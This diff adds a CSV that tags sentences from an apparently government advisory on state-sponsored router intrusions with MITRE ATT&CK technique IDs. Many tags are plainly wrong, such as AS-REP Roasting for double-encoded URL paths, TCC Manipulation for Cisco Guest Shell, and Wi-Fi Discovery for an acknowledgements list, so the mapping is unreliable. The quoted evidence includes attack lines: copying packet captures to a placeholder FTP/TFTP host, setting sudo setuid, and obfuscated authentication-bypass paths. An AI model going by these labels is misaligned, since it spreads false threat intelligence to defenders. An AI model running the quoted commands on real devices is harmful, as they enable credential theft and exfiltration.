@@ -1,0 +1,185 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1584.008,Network Devices,"While these actors focus on large backbone routers of major telecommunications providers, as well as provider edge (PE) and customer edge (CE) routers,",0,True,True
+T1114,Email Collection,they also leverage compromised devices and trusted connections to pivot into other networks.,0,True,True
+T1584,Compromise Infrastructure,they also leverage compromised devices and trusted connections to pivot into other networks.,0,True,True
+T1114.003,Email Forwarding Rule,"These actors often modify routers to maintain persistent, long-term access to networks.",0,True,True
+T1583.005,Botnet,"This activity partially overlaps with cyber threat actor reporting by the cybersecurity industry—commonly referred to as Salt Typhoon, OPERATOR PANDA, RedMike, UNC5807, and GhostEmperor, among others.",0,True,True
+T1001,Data Obfuscation,"These actors often modify routers to maintain persistent, long-term access to networks.",0,True,True
+T1102,Web Service,"This CSA details the tactics, techniques, and procedures (TTPs) leveraged by these APT actors to facilitate detection and threat hunting, and provides mitigation guidance to reduce the risk from these APT actors and their TTPs.",0,True,True
+T1596,Search Open Technical Databases,"This CSA details the tactics, techniques, and procedures (TTPs) leveraged by these APT actors to facilitate detection and threat hunting, and provides mitigation guidance to reduce the risk from these APT actors and their TTPs.",0,True,True
+T1597.001,Threat Intel Vendors,"This CSA details the tactics, techniques, and procedures (TTPs) leveraged by these APT actors to facilitate detection and threat hunting, and provides mitigation guidance to reduce the risk from these APT actors and their TTPs.",0,True,True
+T1665,Hide Infrastructure,"These actors often modify routers to maintain persistent, long-term access to networks.",0,True,True
+T1590.006,Network Security Appliances,Network defenders should ensure any actions taken in response to the CSA are compliant with local laws and regulations within the jurisdictions within which they operate.,1,True,True
+T1596.005,Scan Databases,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,True,True
+T1590,Gather Victim Network Information,The authoring agencies strongly urge network defenders to hunt for malicious activity and to apply the mitigations in this CSA to reduce the threat of Chinese state-sponsored and other malicious cyber activity.,1,True,True
+T1553.001,Gatekeeper Bypass,Enabling SSH access to the underlying Linux host on IOS XR,2,True,True
+T1548.006,TCC Manipulation,Mitigating Guest Shell abuse,2,True,True
+T1590.006,Network Security Appliances,modifying router configurations,3,True,True
+T1590.005,IP Addresses,using virtualized containers on network devices,3,True,True
+T1590.003,Network Trust Dependencies,modifying router configurations for lateral movement pivoting between networks,3,True,True
+T1595.002,Vulnerability Scanning,"The APT actors will likely continue to adapt their tactics as new vulnerabilities are discovered and as targets implement mitigations,",4,True,True
+T1587.004,Exploits,Initial access Investigations associated with these APT actors indicate that they are having considerable success exploiting publicly known common vulnerabilities and exposures (CVEs) and other avoidable weaknesses within compromised infrastructure.,4,True,False
+T1212,Exploitation for Credential Access,"While exploiting CVE-2023-20198, the APT actors used the Web Services Management Agent (WSMA) endpoints /webui_wsma_Http or /webui_wsma_Https to bypass authentication and create unauthorized administrative accounts.",4,True,True
+T1652,Device Driver Discovery,"The following list is not exhaustive and the authoring agencies suspect that the APT actors may target other devices (e.g., Fortinet firewalls, Juniper firewalls, Microsoft Exchange, Nokia routers and switches, Sierra Wireless devices, Sonicwall firewalls, etc.).",4,True,True
+T1556.004,Network Device Authentication,"While exploiting CVE-2023-20198, the APT actors used the Web Services Management Agent (WSMA) endpoints /webui_wsma_Http or /webui_wsma_Https to bypass authentication and create unauthorized administrative accounts.",4,True,True
+T1584.008,Network Devices,"The following list is not exhaustive and the authoring agencies suspect that the APT actors may target other devices (e.g., Fortinet firewalls, Juniper firewalls, Microsoft Exchange, Nokia routers and switches, Sierra Wireless devices, Sonicwall firewalls, etc.).",4,True,True
+T1558.004,AS-REP Roasting,"In some cases, the APT actors obfuscated requests by “double encoding” portions of the path, e.g., /%2577eb%2575i_%2577sma_Http or /%2577eb%2575i_%2577sma_Https.",4,True,False
+T1659,Content Injection,The CVE allows for unauthenticated remote code execution (RCE) on firewalls when GlobalProtect is enabled on specific versions/configurations.,4,True,True
+T1583.004,Server,"The following list is not exhaustive and the authoring agencies suspect that the APT actors may target other devices (e.g., Fortinet firewalls, Juniper firewalls, Microsoft Exchange, Nokia routers and switches, Sierra Wireless devices, Sonicwall firewalls, etc.).",4,True,True
+T1110.002,Password Cracking,"While exploiting CVE-2023-20198, the APT actors used the Web Services Management Agent (WSMA) endpoints /webui_wsma_Http or /webui_wsma_Https to bypass authentication and create unauthorized administrative accounts.",4,True,True
+T1584.008,Network Devices,"The APT actors leverage infrastructure, such as virtual private servers (VPSs) and compromised intermediate routers , that have not been attributable to a publicly known botnet or obfuscation network infrastructure to target telecommunications and network service providers, including ISPs.",5,True,False
+T1090.003,Multi-hop Proxy,"The actors leverage compromised devices and trusted connections or private interconnections (e.g., provider-to-provider or provider-to-customer links) to pivot into other networks .",5,True,True
+T1584,Compromise Infrastructure,"The APT actors leverage infrastructure, such as virtual private servers (VPSs) and compromised intermediate routers , that have not been attributable to a publicly known botnet or obfuscation network infrastructure to target telecommunications and network service providers, including ISPs.",5,True,False
+T1595.001,Scanning IP Blocks,"Additionally, these APT actors often simultaneously exploit large numbers of vulnerable, Internet-exposed devices across many IP addresses and may revisit individual systems for follow-on operations.",5,True,True
+T1210,Exploitation of Remote Services,The APT actors may target edge devices regardless of who owns a particular device. Devices owned by entities who do not align with the actors’ core targets of interest still present opportunities for use in attack pathways into targets of interest.,5,True,True
+T1599.001,Network Address Translation Traversal,"Notably, a number of these techniques can obfuscate the actors’ source IP address in system logs, as their actions may be recorded as originating from local IP addresses .",5,True,True
+T1127,Trusted Developer Utilities Proxy Execution,"In some instances, the actors modify routing and enable traffic mirroring (switch port analyzer (SPAN)/remote SPAN (RSPAN)/encapsulated remote SPAN (ERSPAN) where available) on compromised network devices and configure Generic Routing Encapsulation (GRE)/IPsec tunnels and static routes to achieve",5,True,True
+T1190,Exploit Public-Facing Application,The APT actors may target edge devices regardless of who owns a particular device. Devices owned by entities who do not align with the actors’ core targets of interest still present opportunities for use in attack pathways into targets of interest.,5,True,True
+T1021.004,SSH,The APT actors have been enabling SSH servers and opening external-facing ports on network devices to maintain encrypted remote access.,6,True,False
+T1021.004,SSH,SSH activity from remote or local IP addresses.,6,True,True
+T1021.004,SSH,The actors may add keys to existing SSH services to regain entry into network devices.,6,True,False
+T1021.004,SSH,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",6,True,True
+T1021.004,SSH,"Executing Tcl scripts (e.g., TCLproxy.tcl and map.tcl) on Cisco IOS devices where tclsh was available.",6,True,True
+T1021.004,SSH,"Opening standard and non-standard ports, which can open and expose a variety of different services (e.g., Secure Shell [SSH], Secure File Transfer Protocol [SFTP], Remote Desktop Protocol [RDP], File Transfer Protocol [FTP], HTTP, HTTPS)",6,True,True
+T1571,Non-Standard Port,"Opening standard and non-standard ports, which can open and expose a variety of different services (e.g., Secure Shell [SSH], Secure File Transfer Protocol [SFTP], Remote Desktop Protocol [RDP], File Transfer Protocol [FTP], HTTP, HTTPS)",6,True,True
+T1571,Non-Standard Port,"In some cases, the SSH services were established on high, non-default Transmission Control Protocol (TCP) ports using the port numbering scheme of 22x22 or xxx22, though port patterns may vary across intrusions.",6,True,True
+T1571,Non-Standard Port,Note: HTTP servers have been observed using the port numbering scheme of 18xxx.,6,True,True
+T1090.001,Internal Proxy,The actors may add keys to existing SSH services to regain entry into network devices.,6,True,False
+T1090.002,External Proxy,"Opening standard and non-standard ports, which can open and expose a variety of different services (e.g., Secure Shell [SSH], Secure File Transfer Protocol [SFTP], Remote Desktop Protocol [RDP], File Transfer Protocol [FTP], HTTP, HTTPS)",6,True,True
+T1090.002,External Proxy,"In some cases, the SSH services were established on high, non-default Transmission Control Protocol (TCP) ports using the port numbering scheme of 22x22 or xxx22, though port patterns may vary across intrusions.",6,True,True
+T1602.001,SNMP (MIB Dump),Utilizing SNMPwalk (SNMP GET/WALK) to enumerate devices from APT actor-controlled hosts.,7,True,True
+T1572,Protocol Tunneling,"Creating tunnels over protocols, such as Generic Routing Encapsulation (GRE), multipoint GRE (mGRE), or IPsec, on network devices, presumably based on what would be expected in the environment.",7,True,False
+T1016,System Network Configuration Discovery,Utilizing SNMPwalk (SNMP GET/WALK) to enumerate devices from APT actor-controlled hosts.,7,True,True
+T1090,Proxy,Some of these actions may obscure the APT actors’ source IP address in logs due to being logged as a local IP.,7,True,True
+T1557.003,DHCP Spoofing,None,7,True,False
+T1584.008,Network Devices,"Creating tunnels over protocols, such as Generic Routing Encapsulation (GRE), multipoint GRE (mGRE), or IPsec, on network devices, presumably based on what would be expected in the environment.",7,True,False
+T1571,Non-Standard Port,None,7,True,False
+T1599.001,Network Address Translation Traversal,None,7,True,False
+T1602.002,Network Device Configuration Dump,"Within Guest Shell, running Python (such as siet.py to exploit Cisco Smart Install) and native Linux tooling, installing packages (e.g., via pip/yum where available), parsing and staging locally collected artifacts (e.g., configurations, packet captures) on device storage.",7,True,False
+T1557,Adversary-in-the-Middle,Some of these actions may obscure the APT actors’ source IP address in logs due to being logged as a local IP.,7,True,True
+T1090,Proxy,Some of these actions may obscure the APT actors’ source IP address in logs due to being logged as a local IP.,7,True,True
+T1090.001,Internal Proxy,"leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying,",8,True,True
+T1090.002,External Proxy,"leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying,",8,True,True
+T1219,Remote Access Tools,"leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download,",8,True,True
+T1584.008,Network Devices,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices,",8,True,True
+T1059.008,Network Device CLI,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices,",8,True,True
+T1599.001,Network Address Translation Traversal,"leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying,",8,True,True
+T1542.005,TFTP Boot,"This is achieved either from existing sources in the network (e.g., output of provider scripts) or through active survey of devices and Trivial File Transfer Protocol (TFTP), to include Multiprotocol Label Switching (MPLS) configuration information.",8,True,True
+T1563.001,SSH Hijacking,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH.",8,True,True
+T1205.002,Socket Filters,"leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying,",8,True,True
+T1557.003,DHCP Spoofing,"Leveraging native PCAP functionalities (e.g., Cisco’s Embedded Packet Capture) on routers to collect RADIUS or TACACS+ authentication traffic, which may contain credentials transmitted in cleartext or weakly protected forms.",9,True,True
+T1078,Valid Accounts,"Creating accounts/users and assigning privileges to those accounts, often via modifying router configurations.",9,True,False
+T1040,Network Sniffing,Capturing network traffic containing credentials via compromised routers is a common method for further enabling lateral movement.,9,True,False
+T1599.001,Network Address Translation Traversal,Modifying a router’s TACACS+ server configuration to point to an APT actor- controlled IP address.,9,True,False
+T1584.008,Network Devices,"The APT actors collect traffic at Layer 2 or 3 (depending on the protocol used), largely from Cisco IOS devices; however, targeting of other device types is also likely.",9,True,True
+T1556.004,Network Device Authentication,"Leveraging native PCAP functionalities (e.g., Cisco’s Embedded Packet Capture) on routers to collect RADIUS or TACACS+ authentication traffic, which may contain credentials transmitted in cleartext or weakly protected forms.",9,True,True
+T1056.003,Web Portal Capture,Capturing network traffic containing credentials via compromised routers is a common method for further enabling lateral movement.,9,True,False
+T1003,OS Credential Dumping,"If a router configuration is collected during initial exploitation and contains a weak hashed Cisco Type 5 (MD5) or 7 (legacy, weak reversible encoding) password.",9,True,False
+T1602.002,Network Device Configuration Dump,Modifying a router’s TACACS+ server configuration to point to an APT actor- controlled IP address.,9,True,False
+T1090,Proxy,"Scanning for open ports and services and mirroring (SPAN/RSPAN sessions), allowing traffic monitoring from multiple interfaces.",9,True,False
+T1556.004,Network Device Authentication,Brute forcing and re-using credentials to access Cisco devices.,9,True,True
+T1556.004,Network Device Authentication,"Weak credentials, such as “cisco” as the username and password, are routinely exploited through these techniques.",9,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,"The APT actors often use tunnels, such IPsec and GRE, to conduct C2 and exfiltration activities",10,True,True
+T1090,Proxy,"Analysis indicates that the APT actors leverage separate (potentially multiple) command and control channels for exfiltration to conceal their data theft within the noise of high-traffic nodes, such as proxies and Network Address Translation (NAT) pools",10,True,False
+T1048,Exfiltration Over Alternative Protocol,"The APT actors often use tunnels, such IPsec and GRE, to conduct C2 and exfiltration activities",10,True,True
+T1572,Protocol Tunneling,"The APT actors often use tunnels, such IPsec and GRE, to conduct C2 and exfiltration activities",10,True,True
+T1599.001,Network Address Translation Traversal,"Analysis indicates that the APT actors leverage separate (potentially multiple) command and control channels for exfiltration to conceal their data theft within the noise of high-traffic nodes, such as proxies and Network Address Translation (NAT) pools",10,True,False
+T1020,Automated Exfiltration,Exfiltration may be facilitated due to a lack of policy restraints or system configurations limiting the types of data received by peered ISPs,10,True,True
+T1011,Exfiltration Over Other Network Medium,Exfiltration may be facilitated due to a lack of policy restraints or system configurations limiting the types of data received by peered ISPs,10,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP>,11,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1048.002,Exfiltration Over Asymmetric Encrypted Non-C2 Protocol,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP>,11,True,True
+T1048.002,Exfiltration Over Asymmetric Encrypted Non-C2 Protocol,copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1048.001,Exfiltration Over Symmetric Encrypted Non-C2 Protocol,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP>,11,True,True
+T1048.001,Exfiltration Over Symmetric Encrypted Non-C2 Protocol,copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1048,Exfiltration Over Alternative Protocol,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP>,11,True,True
+T1048,Exfiltration Over Alternative Protocol,copy bootflash:tac.pcap tftp://<IP>/tac.pcap,11,True,True
+T1571,Non-Standard Port,Target port 49 on the above interface - TACACS+,11,True,True
+T1052.001,Exfiltration over USB,None,11,True,False
+T1563.001,SSH Hijacking,None,11,True,False
+T1558.004,AS-REP Roasting,None,11,True,False
+T1021.004,SSH,The APT actors logging in via TCP/57722,12,True,False
+T1548.003,Sudo and Sudo Caching,"granted it sudo privileges (e.g., by editing /etc/sudoers or adding a file under /etc/sudoers.d/)",12,True,True
+T1554,Compromise Host Software Binary,chmod 4755 /usr/bin/sudo,12,True,True
+T1543.002,Systemd Service,service sshd_operns start,12,True,True
+T1584.004,Compromise Infrastructure,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1078,Valid Accounts,Verify the authenticity of any configured local accounts and their permission levels.,13,True,True
+T1557.003,DHCP Spoofing,Check all routing tables to ensure that all routes are authorized and expected.,13,True,True
+T1584.004,Compromise Infrastructure,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1583.004,Server,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1583.004,Server,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1584.008,Network Devices,Verify that any PCAP commands configured on networking equipment are authorized.,13,True,True
+T1584.008,Network Devices,Verify that any PCAP commands configured on networking equipment are authorized.,13,True,True
+T1584.004,Compromise Infrastructure,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1583.004,Server,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1584.004,Compromise Infrastructure,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1583.004,Server,"The APT actors often take steps to protect their established access, such as compromising mail servers or administrator devices/accounts to monitor for signs that their activity has been detected.",13,True,True
+T1571.001,Non-Standard Port,"Monitor network services and tunnels  Monitor for management services running on non-standard ports (SSH, FTP, etc.).",14,False,True
+T1542.005,TFTP Boot,"Unauthorized use of file transfer protocols, such as FTP and TFTP.",14,True,True
+T1090.001,Internal Proxy,"Extensive SSH activity against routers, followed by the establishment of both an incoming tunnel and outgoing tunnel—each of which may leverage different protocols.",14,True,True
+T1048,Exfiltration Over Alternative Protocol,"Monitor network traffic for abnormal volumes of files transfers to internal FTP servers, which the APT actors may use as staging areas prior to data exfiltration.",14,True,True
+T1071.002,File Transfer Protocols,"Unauthorized use of file transfer protocols, such as FTP and TFTP.",14,True,True
+T1095,Non-Application Layer Protocol,"Extensive SSH activity against routers, followed by the establishment of both an incoming tunnel and outgoing tunnel—each of which may leverage different protocols.",14,True,True
+T1059.008,Network Device CLI,"Review logs forwarded from network devices for indications of potential malicious behavior, such as: ... Changes to configuration of devices via non-standard methods or from unexpected locations.",15,True,False
+T1070.007,Clear Network Connection History and Configurations,"Evidence of clearing locally stored logs,",15,True,True
+T1542.004,ROMMONkit,"Alert on creation/start of any on-box packet capture (e.g., monitor capture ... start, Embedded Packet Capture) or SPAN/RSPAN/ERSPAN session definitions, especially those matching TACACS+ (TCP/49) or RADIUS.",15,True,True
+T1542.005,TFTP Boot,"Allowing remote access via non-standard methods or to new locations,",15,True,True
+T1016,System Network Configuration Discovery,Changes to configuration of devices via non-standard methods or from unexpected locations.,15,True,True
+T1556.004,Network Device Authentication,Analyzing internal FTP Server logs for any logins from unexpected sources.,15,True,False
+T1495,Firmware Corruption,Use the product’s run-time memory validation or integrity verification tool to identify any changes to the run-time firmware image.,15,True,True
+T1595.001,Scanning IP Blocks,The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1584.008,Network Devices,The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1590.005,IP Addresses,The following IP indicators were associated with the APT actors’ activity from August 2021 to June 2025.,16,True,True
+T1571,Non-Standard Port,"The custom SFTP client, which is a Linux binary written in Golang, to transfer encrypted archives from one location to another.",16,True,False
+T1599.001,Network Address Translation Traversal,"The custom SFTP client, which is a Linux binary written in Golang, to transfer encrypted archives from one location to another.",16,True,False
+T1558.003,Kerberoasting,"These APT actors are having considerable success using publicly known CVEs to gain access to networks, so organizations are strongly encouraged to prioritize patching in a way that is proportionate to this threat, such as by sequencing patches to address the TLP:CLEAR TLP:CLEAR U/OO/198904-25 | PP- ",18,True,True
+T1584.008,Network Devices,"In at least one instance, the APT actors utilized GRE and MPLS tunnels to move data back to China.",19,True,True
+T1048,Exfiltration Over Alternative Protocol,"An established compromise by these APT actors will likely include recurring, large-scale exfiltration from the compromised network.",19,True,True
+T1686.002,Network Device Firewall,Disable outbound connections from management interfaces to limit possible lateral movement activity between network devices,19,True,True
+T1557.003,DHCP Spoofing,None,19,True,False
+T1599.001,Network Address Translation Traversal,None,19,True,False
+T1584.002,DNS Server,None,19,True,False
+T1542.005,TFTP Boot,None,19,True,False
+T1057,Process Discovery,None,19,True,False
+T1090.001,Internal Proxy,"Apply explicit management-plane ACLs at the control plane (e.g., CoPP/CPPr) to allowlist (i.e., default-deny) and rate-limit management TLP:CLEAR TLP:CLEAR U/OO/198904-25 | PP-25-3703 | September 2025 Ver. 1.1 25 Countering Chinese State-Sponsored Actors Compromise of Networks Worldwide to Feed",20,True,True
+T1090.002,External Proxy,Actor tradecraft includes issuing SNMP SETs to make covert configuration changes,20,True,True
+T1571,Non-Standard Port,"Monitor and alert on non-default high HTTPS ports (e.g., 18xxx) observed in intrusions",20,True,True
+T1602.001,SNMP (MIB Dump),Actor tradecraft includes issuing SNMP SETs to make covert configuration changes,20,True,True
+T1686.002,Network Device Firewall,"Apply explicit management-plane ACLs at the control plane (e.g., CoPP/CPPr) to allowlist (i.e., default-deny) and rate-limit management",20,True,True
+T1205.002,Socket Filters,"Apply explicit management-plane ACLs at the control plane (e.g., CoPP/CPPr) to allowlist (i.e., default-deny) and rate-limit management",20,True,True
+T1584.003,Virtual Private Server,"For devices that do not support ACLs, place on a separate management Virtual Local Area Network (VLAN); an ACL can be applied to this management VLAN from an upstream device, such as a router or Layer 3 switch",20,True,True
+T1686,Disable or Modify System Firewall,"Apply explicit management-plane ACLs at the control plane (e.g., CoPP/CPPr) to allowlist (i.e., default-deny) and rate-limit management",20,True,True
+T1572,Protocol Tunneling,Enable AAA command accounting for privileged commands to record any attempts to invoke those commands.,21,True,True
+T1571,Non-Standard Port,Alert on additions that steer traffic toward non-standard GRE/IPsec endpoints or unexpected next hops.,21,True,True
+T1573,Encrypted Channel,"Ensure all logs sent to a centralized logging server are transmitted via a secure, authenticated, and encrypted channel (such as IPsec, TLS, or SSH tunnels).",21,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,"Audit for IPv6-reachable management services and tunnels, as the APT actors’ infrastructure includes IPv6 addresses.",21,True,True
+T1030,Data Transfer Size Limits,"Enforce per-protocol rate limits (particularly for SSH, HTTPS, SNMP, TACACS+/RADIUS) to blunt credential-guessing and slow “low-and-slow",21,True,True
+T1584,Compromise Infrastructure,"Audit for IPv6-reachable management services and tunnels, as the APT actors’ infrastructure includes IPv6 addresses.",21,True,True
+T1600.001,Reduce Key Space,Protect local credentials on Cisco networking devices using Type 8 (PBKDF2-SHA-256) where supported.,22,True,True
+T1600.002,Disable Crypto Hardware,Disable the Cisco Smart Install feature.,22,True,True
+T1048.003,Exfiltration Over Unencrypted Non-C2 Protocol,"Disable outbound connections from the VTYs (e.g., transport output none).",22,True,True
+T1571,Non-Standard Port,Audit for unexpected enablement of IOS XR host SSH (sshd_operns) on TCP/57722.,22,True,True
+T1059.013,Container CLI/API,"For IOS XE, run guestshell disable to stop the container.",23,True,True
+T1059.013,Container CLI/API,"For NX-OS, run guestshell disable to stop the container.",23,True,True
+T1059.013,Container CLI/API,Use guestshell destroy to uninstall it and return resources to the system.,23,True,True
+T1059.008,Network Device CLI,Confirm with show guestshell / show iox.,23,True,True
+T1059.008,Network Device CLI,Confirm with show guestshell.,23,True,True
+T1590.006,Network Security Appliances,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1590.003,Network Trust Dependencies,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1599.001,Network Address Translation Traversal,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1016.002,Wi-Fi Discovery,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1114.003,Email Forwarding Rule,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1001,Data Obfuscation,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1584.008,Network Devices,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1686.002,Network Device Firewall,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1596,Search Open Technical Databases,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1600,Weaken Encryption,"The NSA Cybersecurity Collaboration Center, along with the authoring agencies, acknowledge Amazon Web Services (AWS) Security, Cisco Security & Trust, Cisco Talos, CrowdStrike, Google Mandiant, Google Threat Intelligence, GreyNoise, Microsoft, PwC Threat Intelligence, and additional industry partner",24,True,True
+T1590.006,Network Security Appliances,Likely or confirmed compromised routing equipment connected to or used by government networks;,25,True,True
+T1596.002,WHOIS,Visit cyber.gov.au or call 1300 292 371 (1300 CYBER 1) to report cybersecurity incidents and access alerts and advisories.,25,True,True
+T1597.001,Threat Intel Vendors,Report incidents by emailing CCCS at contact@cyber.gc.ca.,25,True,True
+T1593,Search Open Websites/Domains,Visit https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aise.,26,True,True
+T1593,Search Open Websites/Domains,Visit https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi.,26,True,True
+T1593,Search Open Websites/Domains,https://report.ncsc.gov.uk/,26,True,True
+T1593,Search Open Websites/Domains,https://www.ofcom.org.uk,26,True,True
+T1596.003,Digital Certificates,https://report.ncsc.gov.uk/,26,True,True
+T1596.003,Digital Certificates,https://www.ofcom.org.uk,26,True,True
